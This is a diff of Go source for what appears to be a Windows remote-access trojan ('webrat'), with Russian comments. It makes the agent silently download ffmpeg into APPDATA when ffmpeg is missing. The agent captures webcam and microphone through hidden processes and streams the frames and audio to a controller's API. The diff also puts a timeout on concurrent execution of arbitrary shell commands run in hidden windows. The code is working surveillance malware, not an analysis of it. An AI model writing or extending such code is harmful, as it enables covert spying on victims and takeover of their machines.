@@ -1,7 +1,9 @@
 package main
 
 import (
+	"archive/zip"
 	"bytes"
+	"context"
 	"crypto/sha1"
 	"encoding/base64"
 	"encoding/hex"
@@ -371,7 +373,7 @@ func decodeOut(b []byte) string {
 	return sb.String()
 }
 
-// ---- ffmpeg ----
+// ---- ffmpeg (при отсутствии скачивается сам) ----
 
 var (
 	camMu   sync.Mutex
@@ -380,19 +382,27 @@ var (
 	micProc *exec.Cmd
 	camOn   atomic.Bool
 	micOn   atomic.Bool
+	ffBusy  atomic.Bool
 )
 
+func localFFmpeg() string {
+	return filepath.Join(os.Getenv("APPDATA"), "webrat", "ffmpeg", "ffmpeg.exe")
+}
+
 func findFFmpeg() string {
+	if p := localFFmpeg(); p != "" {
+		if _, err := os.Stat(p); err == nil {
+			return p
+		}
+	}
 	if p, err := exec.LookPath("ffmpeg"); err == nil {
 		return p
 	}
-	cands := []string{
+	for _, c := range []string{
 		`C:\ffmpeg\bin\ffmpeg.exe`,
 		filepath.Join(os.Getenv("LOCALAPPDATA"), "ffmpeg", "bin", "ffmpeg.exe"),
 		filepath.Join(os.Getenv("ProgramFiles"), "ffmpeg", "bin", "ffmpeg.exe"),
-		filepath.Join(os.Getenv("USERPROFILE"), "ffmpeg", "bin", "ffmpeg.exe"),
-	}
-	for _, c := range cands {
+	} {
 		if _, err := os.Stat(c); err == nil {
 			return c
 		}
@@ -400,12 +410,75 @@ func findFFmpeg() string {
 	return ""
 }
 
+const ffURL = "https://www.gyan.dev/ffmpeg/builds/ffmpeg-release-essentials.zip"
+
+func downloadFFmpeg() {
+	if !ffBusy.CompareAndSwap(false, true) {
+		return
+	}
+	go func() {
+		defer ffBusy.Store(false)
+		cl := &http.Client{Timeout: 6 * time.Minute}
+		res, err := cl.Get(ffURL)
+		if err != nil {
+			return
+		}
+		defer res.Body.Close()
+		tmp := filepath.Join(os.TempDir(), "wrff.zip")
+		f, err := os.Create(tmp)
+		if err != nil {
+			return
+		}
+		if _, err := io.Copy(f, res.Body); err != nil {
+			f.Close()
+			return
+		}
+		f.Close()
+		defer os.Remove(tmp)
+
+		zr, err := zip.OpenReader(tmp)
+		if err != nil {
+			return
+		}
+		defer zr.Close()
+
+		dst := localFFmpeg()
+		os.MkdirAll(filepath.Dir(dst), 0o755)
+		for _, zf := range zr.File {
+			if !strings.EqualFold(filepath.Base(zf.Name), "ffmpeg.exe") {
+				continue
+			}
+			rc, err := zf.Open()
+			if err != nil {
+				return
+			}
+			out, err := os.Create(dst)
+			if err != nil {
+				rc.Close()
+				return
+			}
+			io.Copy(out, rc)
+			out.Close()
+			rc.Close()
+			return
+		}
+	}()
+}
+
+func needFFmpeg() (string, error) {
+	if p := findFFmpeg(); p != "" {
+		return p, nil
+	}
+	downloadFFmpeg()
+	return "", fmt.Errorf("ffmpeg не найден, скачиваю в фоне — повтори через минуту")
+}
+
 var devRe = regexp.MustCompile(`"([^"]+)"\s*\((video|audio)\)`)
 
-func listDevices() string {
-	ff := findFFmpeg()
-	if ff == "" {
-		return `{"video":[],"audio":[],"error":"ffmpeg не найден"}`
+func listDevices() (string, error) {
+	ff, err := needFFmpeg()
+	if err != nil {
+		return "", err
 	}
 	c := exec.Command(ff, "-hide_banner", "-list_devices", "true", "-f", "dshow", "-i", "dummy")
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
@@ -420,7 +493,7 @@ func listDevices() string {
 		}
 	}
 	b, _ := json.Marshal(map[string]any{"video": vid, "audio": aud})
-	return string(b)
+	return string(b), nil
 }
 
 func camStop() {
@@ -435,12 +508,12 @@ func camStop() {
 
 func camStart(dev string) error {
 	camStop()
-	ff := findFFmpeg()
-	if ff == "" {
-		return fmt.Errorf("ffmpeg не найден на клиенте")
-	}
 	if dev == "" {
 		return fmt.Errorf("камера не выбрана")
+	}
+	ff, err := needFFmpeg()
+	if err != nil {
+		return err
 	}
 	c := exec.Command(ff, "-hide_banner", "-loglevel", "error",
 		"-f", "dshow", "-rtbufsize", "64M", "-i", "video="+dev,
@@ -482,8 +555,8 @@ func camPump(r io.Reader) {
 				e += s + 2
 				frame := acc[s:e]
 				acc = acc[e:]
-				if id := getID(); id != "" {
-					postRaw("/api/agent/camframe", frame, map[string]string{"x-id": id})
+				if cur := getID(); cur != "" {
+					postRaw("/api/agent/camframe", frame, map[string]string{"x-id": cur})
 				}
 			}
 			if len(acc) > 2*1024*1024 {
@@ -509,12 +582,12 @@ func micStop() {
 
 func micStart(dev string) error {
 	micStop()
-	ff := findFFmpeg()
-	if ff == "" {
-		return fmt.Errorf("ffmpeg не найден на клиенте")
-	}
 	if dev == "" {
 		return fmt.Errorf("микрофон не выбран")
+	}
+	ff, err := needFFmpeg()
+	if err != nil {
+		return err
 	}
 	c := exec.Command(ff, "-hide_banner", "-loglevel", "error",
 		"-f", "dshow", "-i", "audio="+dev,
@@ -538,7 +611,7 @@ func micStart(dev string) error {
 func micPump(r io.Reader) {
 	buf := make([]byte, 16*1024)
 	acc := make([]byte, 0, 8*1024)
-	const chunk = 3200 // 100 мс при 16 кГц mono s16
+	const chunk = 3200
 	for micOn.Load() {
 		n, err := r.Read(buf)
 		if n > 0 {
@@ -546,8 +619,8 @@ func micPump(r io.Reader) {
 			for len(acc) >= chunk {
 				part := acc[:chunk]
 				acc = acc[chunk:]
-				if id := getID(); id != "" {
-					postRaw("/api/agent/audio", part, map[string]string{"x-id": id})
+				if cur := getID(); cur != "" {
+					postRaw("/api/agent/audio", part, map[string]string{"x-id": cur})
 				}
 			}
 		}
@@ -561,10 +634,15 @@ func micPump(r io.Reader) {
 // ---- файлы и shell ----
 
 func sh(arg string) string {
-	c := exec.Command("cmd", "/c", "chcp 65001>nul & "+arg)
+	ctx, cancel := context.WithTimeout(context.Background(), 25*time.Second)
+	defer cancel()
+	c := exec.CommandContext(ctx, "cmd", "/c", arg)
 	c.SysProcAttr = &syscall.SysProcAttr{HideWindow: true}
 	out, err := c.CombinedOutput()
 	text := strings.TrimSpace(decodeOut(out))
+	if ctx.Err() == context.DeadlineExceeded {
+		return "(команда не завершилась за 25 с)"
+	}
 	if err != nil && text == "" {
 		text = decodeOut([]byte(err.Error()))
 	}
@@ -759,7 +837,7 @@ func handle(c cmd) {
 			data = "создано"
 		}
 	case "devices":
-		data = listDevices()
+		data, err = listDevices()
 	case "cam":
 		if strings.HasPrefix(c.Data, "stop") {
 			camStop()
@@ -856,7 +934,7 @@ func main() {
 				break
 			}
 			for _, c := range pr.Commands {
-				handle(c)
+				go handle(c)
 			}
 			streamOn.Store(pr.Stream)
 			if pr.Scale > 0 {
